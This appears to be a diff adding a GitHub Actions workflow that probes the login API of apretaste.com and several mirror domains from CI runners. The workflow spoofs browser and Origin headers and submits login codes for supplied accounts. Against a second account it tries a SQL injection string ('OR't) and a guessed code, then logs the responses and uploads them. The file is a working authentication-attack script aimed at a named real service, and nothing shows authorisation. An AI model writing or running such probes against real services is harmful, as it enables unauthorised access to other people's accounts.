@@ -1,0 +1,72 @@
+name: http-probe2
+
+on:
+  workflow_dispatch:
+    inputs:
+      email:
+        description: account email (positive)
+        required: false
+        default: ''
+      code:
+        description: correct pin
+        required: false
+        default: ''
+      email2:
+        description: second account for wrong/sqli/correct series
+        required: false
+        default: ''
+      code2:
+        description: pin for second account
+        required: false
+        default: ''
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: probe
+        env:
+          EMAIL: ${{ inputs.email }}
+          CODE: ${{ inputs.code }}
+          EMAIL2: ${{ inputs.email2 }}
+          CODE2: ${{ inputs.code2 }}
+        run: |
+          set +e
+          mkdir -p out
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/159.0.0.0 Safari/537.36'
+          IP4=$(curl -s4 -m 10 https://api.ipify.org)
+          echo "IP4: $IP4" | tee out/p2.txt
+          post() { curl -s -m 15 -o /tmp/pb -w '%{http_code} %{size_download}' -X POST "$1" -H 'Content-Type: application/json' -H 'Accept: application/json' -H 'Origin: https://apretaste.com' -H 'Referer: https://apretaste.com/' -H "User-Agent: $UA" "${@:3}" ${2:+-d "$2"}; }
+          first_ok=''
+          for h in apretaste.com apretaste.net apretaste.org mamirriqui.store mamirriqui.online papirriqui.store papirriqui.online; do
+            R=$(post "https://$h/api/v1/init" '{}')
+            SID=$(python3 -c "import json;print(json.load(open('/tmp/pb')).get('token',''))" 2>/dev/null)
+            R2=$(post "https://$h/api/v1/login_code" "{\"email\":\"$EMAIL\",\"code\":\"$CODE\"}" -H "Cookie: sid=$SID" -H "X-App-Token: $SID")
+            BODY=$(head -c 160 /tmp/pb | tr '\n' ' ')
+            echo "host $h init=[$R] lc=[$R2] body=$BODY" | tee -a out/p2.txt
+            case "$R2" in 200*) [ -z "$first_ok" ] && first_ok="$h";; esac
+          done
+          echo "first_ok=$first_ok" | tee -a out/p2.txt
+          if [ -n "$first_ok" ] && [ -n "$EMAIL2" ]; then
+            R=$(post "https://$first_ok/api/v1/init" '{}')
+            SID=$(python3 -c "import json;print(json.load(open('/tmp/pb')).get('token',''))" 2>/dev/null)
+            echo "== code series on $first_ok (sid ${SID:0:8})" | tee -a out/p2.txt
+            for c in 00000 "'OR't" "$CODE2"; do
+              R2=$(post "https://$first_ok/api/v1/login_code" "{\"email\":\"$EMAIL2\",\"code\":\"$c\"}" -H "Cookie: sid=$SID" -H "X-App-Token: $SID")
+              echo "code=[$c] -> [$R2] $(head -c 200 /tmp/pb | tr '\n' ' ')" | tee -a out/p2.txt
+            done
+          fi
+          echo "== login_email app-layer check" | tee -a out/p2.txt
+          R=$(post "https://apretaste.com/api/v1/init" '{}')
+          SID=$(python3 -c "import json;print(json.load(open('/tmp/pb')).get('token',''))" 2>/dev/null)
+          R=$(post "https://apretaste.com/api/v1/login_email" "{\"email\":\"$EMAIL\"}" -H "Cookie: sid=$SID" -H "X-App-Token: $SID")
+          echo "login_email -> [$R] $(head -c 200 /tmp/pb | tr '\n' ' ')" | tee -a out/p2.txt
+          echo done > out/done.txt
+      - name: upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: http2-result
+          path: out/
+          retention-days: 7
